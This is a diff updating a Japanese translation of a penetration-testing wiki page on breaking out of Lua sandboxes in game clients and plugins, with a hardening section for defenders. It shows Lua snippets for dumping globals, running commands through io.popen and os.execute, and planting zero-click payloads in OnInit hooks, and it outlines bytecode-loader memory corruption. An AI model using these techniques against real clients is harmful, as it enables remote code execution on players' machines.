@@ -1,18 +1,19 @@
-# Lua sandbox の bypass（embedded VM、game client）
+# <span class="translation-source-anchor" id="bypass-lua-sandboxes-embedded-vms-game-clients"></span>Luaサンドボックスを突破する（組み込みVM、ゲームクライアント）
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-このページでは、アプリケーション（特に game client、plugin、アプリ内 scripting engine）に組み込まれた Lua「sandbox」を列挙し、突破するための実践的な手法をまとめます。多くの engine は制限された Lua 環境を公開しますが、強力な global への到達経路を残しているため、任意の command execution や、bytecode loader が公開されている場合には native memory corruption さえ可能になります。
+このページでは、アプリケーション（特にゲームクライアント、プラグイン、アプリ内スクリプトエンジン）に組み込まれたLua「サンドボックス」を列挙し、突破するための実践的な手法を紹介します。多くのエンジンは制限付きのLua環境を公開していますが、強力なグローバル変数にアクセスできる状態のままになっており、バイトコードローダーが公開されている場合は、任意のコマンド実行やネイティブメモリの破壊さえ可能になります。
 
-主なポイント:
-- VM を未知の環境として扱い、_G を列挙して、到達可能な危険な primitive を見つける。
-- stdout/print がブロックされている場合は、VM 内の UI/IPC channel を output sink として悪用し、結果を確認する。
-- io/os が公開されていれば、直接 command execution（io.popen、os.execute）が可能なことが多い。
-- load/loadstring/loadfile が公開されていれば、細工した Lua bytecode を実行することで、一部の version では memory safety を破壊できる（≤5.1 では verifier を bypass 可能、5.2 では verifier が削除済み）。これにより高度な exploitation が可能になる。
+主な機能:
+- VMを未知の環境として扱い、_Gを列挙して、危険なプリミティブのうち何にアクセスできるかを調べましょう。
+- stdout/printがブロックされている場合は、VM内のUI/IPCチャネルを出力先として悪用し、結果を確認しましょう。
+- io/osが公開されていれば、多くの場合、コマンドを直接実行できます（io.popen、os.execute）。
+- load/loadstring/loadfileが公開されていれば、細工したLuaバイトコードの実行によって、一部のバージョンではメモリ安全性を破れる可能性があります（≤5.1では検証器を回避可能、5.2では検証器が削除されています）。これにより、高度なエクスプロイトが可能になります。
 
-## sandbox 環境を列挙する
+## <span class="translation-source-anchor" id="enumerate-the-sandboxed-environment"></span>サンドボックス環境を列挙する
 
-- global environment を dump して、到達可能な table/function を一覧化する:
+- グローバル環境をダンプして、アクセス可能なテーブルや関数を洗い出します。
+
 ```lua
 -- Minimal _G dumper for any Lua sandbox with some output primitive `out`
 local function dump_globals(out)
@@ -22,7 +23,9 @@ local function dump_globals(out)
   end
 end
 ```
-- print() が利用できない場合は、VM 内のチャネルを転用します。サウンド呼び出し後にのみチャット出力が機能する MMO のハウジングスクリプト VM の例では、以下のように信頼性の高い出力関数を構築します。<sup>[[1]](#references)</sup>
+
+- print()が使えない場合は、VM内のチャネルを別の用途に使いましょう。以下は、サウンド呼び出し後にのみチャット出力が機能する、MMOのハウジング用スクリプトVMの例です。このコードは安定した出力関数を作成します。<sup>[[1]](#references)</sup>
+
 ```lua
 -- Build an output channel using in-game primitives
 local function ButlerOut(label)
@@ -39,11 +42,13 @@ function OnMenu(menuNum)
   dump_globals(out)
 end
 ```
-このパターンを対象に合わせて一般化してください。文字列を受け付ける textbox、toast、logger、または UI callback は、reconnaissance 用の stdout として機能します。
 
-## io/os が公開されている場合の直接的なコマンド実行
+対象に合わせてこのパターンを応用しましょう。文字列を受け取るテキストボックス、トースト通知、ロガー、UIコールバックは、どれも偵察時の標準出力として機能します。
 
-sandbox が標準ライブラリの io または os を引き続き公開している場合、すぐに command execution が可能である可能性が高いです：
+## <span class="translation-source-anchor" id="direct-command-execution-if-ioos-is-exposed"></span>io/osが公開されている場合の直接コマンド実行
+
+サンドボックスで標準ライブラリのioまたはosが引き続き公開されているなら、すぐにコマンドを実行できる可能性があります。
+
 ```lua
 -- Windows example
 io.popen("calc.exe")
@@ -52,33 +57,37 @@ io.popen("calc.exe")
 os.execute("/usr/bin/id")
 io.popen("/bin/sh -c 'id'")
 ```
-注記：
 
-- 実行はクライアントプロセス内で行われるため、外部デバッガーをブロックする多くのアンチチート／アンチデバッグ層でも、VM内でのプロセス作成は防げません。
-- 次の項目も確認してください：package.loadlib（任意のDLL/.so読み込み）、native modulesを使用したrequire、LuaJITのffi（存在する場合）、およびdebug library（VM内で権限を昇格させられる可能性があります）。
+Notes:
 
-## auto-run callbacksによるゼロクリックトリガー
+- 実行はクライアントプロセス内で行われます。外部デバッガーをブロックする多くのアンチチート／アンチデバッグ層も、VM内でのプロセス生成は阻止できません。
+- 次の項目も確認してください。package.loadlib（任意のDLL/.soの読み込み）、ネイティブモジュールを伴うrequire、LuaJITのffi（存在する場合）、debugライブラリ（VM内で権限を引き上げられる可能性があります）。
 
-ホストアプリケーションがクライアントにスクリプトをプッシュし、VMがauto-run hooks（例：OnInit/OnLoad/OnEnter）を公開している場合は、スクリプトの読み込み直後にドライブバイ侵害を実行できるよう、そこにpayloadを配置します:<sup>[[1]](#references)</sup>
+## <span class="translation-source-anchor" id="zero-click-triggers-via-auto-run-callbacks"></span>自動実行コールバックによるゼロクリックトリガー
+
+ホストアプリケーションがスクリプトをクライアントに送り、VMが自動実行フック（OnInit/OnLoad/OnEnterなど）を公開している場合は、スクリプトの読み込みと同時にドライブバイ侵害を実現できるよう、ペイロードをそこに配置します。<sup>[[1]](#references)</sup>
+
 ```lua
 function OnInit()
   io.popen("calc.exe") -- or any command
 end
 ```
-同等の callback（OnLoad、OnEnter など）は、script が client に自動的に送信・実行される場合にこの technique を一般化します。
 
-## recon 中に探すべき危険な primitive
+スクリプトがクライアントに送信され、自動的に実行される場合、同等のコールバック（OnLoad、OnEnterなど）にもこの手法を応用できます。
 
-_G の enumeration 中に、特に以下を探します。
-- io、os: io.popen、os.execute、file I/O、env access。
-- load、loadstring、loadfile、dofile: source または bytecode を実行します。信頼できない bytecode の loading に対応します。
-- package、package.loadlib、require: dynamic library loading と module surface。
-- debug: setfenv/getfenv（≤5.1）、getupvalue/setupvalue、getinfo、および hooks。
-- LuaJIT のみ: ffi.cdef、ffi.load により native code を直接呼び出します。
+## <span class="translation-source-anchor" id="dangerous-primitives-to-hunt-during-recon"></span>偵察時に探すべき危険なプリミティブ
 
-最小限の使用例（到達可能な場合）:
+_Gを列挙する際は、特に次の項目を探してください。
+- io、os：io.popen、os.execute、ファイルI/O、環境へのアクセス。
+- load、loadstring、loadfile、dofile：ソースまたはバイトコードを実行します。信頼できないバイトコードの読み込みにつながります。
+- package、package.loadlib、require：動的ライブラリの読み込みとモジュールの攻撃対象領域。
+- デバッグ：setfenv/getfenv（≤5.1）、getupvalue/setupvalue、getinfo、フック。
+- LuaJIT限定：ffi.cdef、ffi.loadを使ってネイティブコードを直接呼び出す。
 
-Lua の loader API は version によって変更されています。Lua 5.1 では、`load` は reader function から読み込み、`loadstring` は string から読み込みます。Lua 5.2 の `load` は string または reader function のいずれかを受け付け、`loadstring` はその equivalent として deprecated です。<sup>[[5]](#references)[[6]](#references)</sup>
+最小限の使用例（アクセス可能な場合）：
+
+LuaのローダーAPIはバージョンによって変更されています。Lua 5.1では、`load`はリーダー関数から読み込み、`loadstring`は文字列から読み込みます。Lua 5.2の`load`は文字列とリーダー関数のどちらも受け付け、`loadstring`はその同等機能として非推奨になりました。<sup>[[5]](#references)[[6]](#references)</sup>
+
 ```lua
 -- Lua 5.2+ source loader; Lua 5.1 use loadstring("return 1+1")
 local f = load("return 1+1")
@@ -93,28 +102,29 @@ print(g())
 local mylib = package.loadlib("./libfoo.so", "luaopen_foo")
 local foo = mylib()
 ```
-## オプションの権限昇格: Lua bytecode loaders の悪用
 
-load/loadstring/loadfile に到達可能で、io/os が制限されている場合、細工した Lua bytecode の実行によってメモリ開示およびメモリ破壊プリミティブにつながる可能性があります。主な事実:
-- Lua ≤ 5.1 には、既知の bypass が存在する bytecode verifier が組み込まれていました。<sup>[[4]](#references)</sup>
-- Lua 5.2 では verifier が完全に削除されました（公式見解: アプリケーション側で precompiled chunk を拒否すべき）。そのため、bytecode loading が禁止されていない場合、attack surface が拡大します。<sup>[[2]](#references)[[3]](#references)</sup>
-- 一般的なワークフローは、VM 内の出力を介してポインタを leak し、type confusion（FORLOOP やその他の opcode 周辺など）を作り出す bytecode を細工し、その後 arbitrary read/write または native code execution に pivot するというものです。<sup>[[2]](#references)[[4]](#references)</sup>
+## <span class="translation-source-anchor" id="optional-escalation-abusing-lua-bytecode-loaders"></span>任意のエスカレーション：Luaバイトコードローダーの悪用
 
-この経路は engine/version-specific であり、RE が必要です。詳細な分析、exploit primitives、ゲームにおける example gadgetry については references を参照してください。
+load/loadstring/loadfileにアクセスできる一方でio/osが制限されている場合、細工されたLuaバイトコードを実行すると、メモリの漏えいや破壊を可能にするプリミティブにつながることがあります。主な事実：
+- Lua ≤ 5.1には、既知のバイパス手法があるバイトコード検証器が搭載されていました。<sup>[[4]](#references)</sup>
+- Lua 5.2では検証器が完全に削除されました（公式見解：アプリケーションはプリコンパイル済みチャンクを拒否すべき）。そのため、バイトコードの読み込みが禁止されていない場合、攻撃対象領域が広がります。<sup>[[2]](#references)[[3]](#references)</sup>
+- 典型的な手順：VM内の出力を通じてポインターを漏えいさせ、型の混同を引き起こすバイトコード（例：FORLOOPやその他のオペコード周辺）を作成し、その後、任意の読み書きやネイティブコード実行へと移行します。<sup>[[2]](#references)[[4]](#references)</sup>
 
-## Detection and hardening notes (for defenders)
+この手法はエンジンやバージョンに固有であり、リバースエンジニアリングが必要です。詳しい分析、エクスプロイトのプリミティブ、ゲームでのガジェットの例については参考資料を参照してください。
 
-- Server side: user scripts を reject または rewrite し、安全な API を allowlist し、io、os、load/loadstring/loadfile/dofile、package.loadlib、debug、ffi を strip または bind-empty します。
-- Client side: 最小限の _ENV で Lua を実行し、bytecode loading を禁止し、strict な bytecode verifier または signature checks を再導入し、client process からの process creation を block します。
-- Telemetry: script load の直後に発生した gameclient → child process creation を alert し、UI/chat/script events と correlate します。
+## <span class="translation-source-anchor" id="detection-and-hardening-notes-for-defenders"></span>検知と強化に関する注意事項（防御側向け）
+
+- サーバー側：ユーザースクリプトを拒否または書き換える。安全なAPIのみを許可リストに登録する。io、os、load/loadstring/loadfile/dofile、package.loadlib、debug、ffiを削除するか、空の環境に束縛する。
+- クライアント側：Luaを最小限の_ENVで実行し、バイトコードの読み込みを禁止する。厳格なバイトコード検証器または署名チェックを再導入し、クライアントプロセスからのプロセス生成をブロックする。
+- テレメトリー：スクリプト読み込み直後のgameclient → 子プロセス生成を検知し、UI／チャット／スクリプトのイベントと関連付ける。
 
 ## <span class="translation-source-anchor" id="references"></span>参考資料
 
-- [1] [This House is Haunted: AION client（housing Lua VM）における10年前の RCE](https://appsec.space/posts/aion-housing-exploit/)
-- [2] [Bytecode Breakdown: Factorio の Lua Security Flaws を解明する](https://memorycorruption.net/posts/rce-lua-factorio/)
-- [3] [lua-l (2009): bytecode verifier の廃止に関する Discussion](https://web.archive.org/web/20230308193701/https://lua-users.org/lists/lua-l/2009-03/msg00039.html)
-- [4] [Lua 5.1 bytecode の Exploiting（verifier bypasses/notes 付き gist）](https://gist.github.com/ulidtko/51b8671260db79da64d193e41d7e7d16)
-- [5] [Lua 5.1 Reference Manual](https://www.lua.org/manual/5.1/manual.html#pdf-loadstring)
-- [6] [Lua 5.2 Reference Manual](https://www.lua.org/manual/5.2/manual.html#pdf-load)
+- [1] [AIONクライアント（Lua VM搭載）における10年前のRCE「This House is Haunted」](https://appsec.space/posts/aion-housing-exploit/)
+- [2] [バイトコードの分析：FactorioにおけるLuaセキュリティ上の欠陥を解き明かす](https://memorycorruption.net/posts/rce-lua-factorio/)
+- [3] [lua-l（2009年）：バイトコード検証器の廃止に関する議論](https://web.archive.org/web/20230308193701/https://lua-users.org/lists/lua-l/2009-03/msg00039.html)
+- [4] [Lua 5.1バイトコードの悪用（検証器のバイパス手法と注記をまとめたgist）](https://gist.github.com/ulidtko/51b8671260db79da64d193e41d7e7d16)
+- [5] [Lua 5.1リファレンスマニュアル](https://www.lua.org/manual/5.1/manual.html#pdf-loadstring)
+- [6] [Lua 5.2リファレンスマニュアル](https://www.lua.org/manual/5.2/manual.html#pdf-load)
 
 {{#include ../../../banners/hacktricks-training.md}}
